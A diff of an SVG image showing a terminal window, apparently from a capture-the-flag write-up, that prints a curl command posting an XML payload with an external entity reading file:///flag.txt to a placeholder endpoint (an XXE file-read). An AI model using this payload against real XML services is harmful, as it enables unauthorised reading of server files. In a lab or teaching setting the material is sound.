@@ -1,34 +1,31 @@
-<svg xmlns="http://www.w3.org/2000/svg" width="1000" height="276" viewBox="0 0 1000 276" font-family="ui-monospace, 'SF Mono', 'Cascadia Code', 'Cascadia Mono', Consolas, 'Courier New', monospace">
-<rect x="0.5" y="0.5" width="999" height="275" rx="12" fill="#1e212b" stroke="#121520"/>
+<svg xmlns="http://www.w3.org/2000/svg" width="1000" height="252" viewBox="0 0 1000 252" font-family="ui-monospace, 'SF Mono', 'Cascadia Code', 'Cascadia Mono', Consolas, 'Courier New', monospace">
+<rect x="0.5" y="0.5" width="999" height="251" rx="12" fill="#1e212b" stroke="#121520"/>
 <path d="M0.5 40 V12.5 Q0.5 0.5 12.5 0.5 H987.5 Q999.5 0.5 999.5 12.5 V40 Z" fill="#2a2e3a" stroke="#121520"/>
 <line x1="0.5" y1="40" x2="999.5" y2="40" stroke="#121520"/>
 <circle cx="22" cy="20.0" r="6" fill="#ff5f57"/>
 <circle cx="42" cy="20.0" r="6" fill="#febc2e"/>
 <circle cx="62" cy="20.0" r="6" fill="#28c840"/>
-<text x="500.0" y="20.0" fill="#e7eaf0" font-size="14" text-anchor="middle" dominant-baseline="central" font-weight="500">Terminal - bibliotech solve  (XXE)</text>
+<text x="500.0" y="20.0" fill="#e7eaf0" font-size="14" text-anchor="middle" dominant-baseline="central" font-weight="500">Terminal - BiblioTech (XXE)</text>
 <text y="77" font-size="15" xml:space="preserve">
 <tspan x="24" fill="#6cc0ff">$</tspan>
 <tspan fill="#d7dbe3">curl -s https://&lt;instance&gt;/&lt;endpoint&gt; \</tspan>
 </text>
 <text y="101" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#c7ccd6">    -H 'Content-Type: application/xml' \</tspan>
+<tspan x="24" fill="#c7ccd6">  -H 'Content-Type: application/xml' \</tspan>
 </text>
 <text y="125" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#c7ccd6">    --data-binary '&lt;?xml version="1.0"?&gt;</tspan>
+<tspan x="24" fill="#c7ccd6">  --data-binary '&lt;?xml version="1.0"?&gt;</tspan>
 </text>
 <text y="149" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#c7ccd6">  &lt;!DOCTYPE data [</tspan>
+<tspan x="24" fill="#c7ccd6">&lt;!DOCTYPE data [</tspan>
 </text>
 <text y="173" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#c7ccd6">    &lt;!ENTITY xxe SYSTEM "file:///flag.txt"&gt;</tspan>
+<tspan x="24" fill="#c7ccd6">  &lt;!ENTITY xxe SYSTEM "file:///flag.txt"&gt;</tspan>
 </text>
 <text y="197" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#c7ccd6">  ]&gt;</tspan>
+<tspan x="24" fill="#c7ccd6">]&gt;</tspan>
 </text>
 <text y="221" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#c7ccd6">  &lt;data&gt;&lt;title&gt;&amp;xxe;&lt;/title&gt;&lt;/data&gt;'</tspan>
-</text>
-<text y="245" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#7a8291"># the external entity is reflected back inside &lt;title&gt;</tspan>
+<tspan x="24" fill="#c7ccd6">&lt;data&gt;&lt;title&gt;&amp;xxe;&lt;/title&gt;&lt;/data&gt;'</tspan>
 </text>
 </svg>
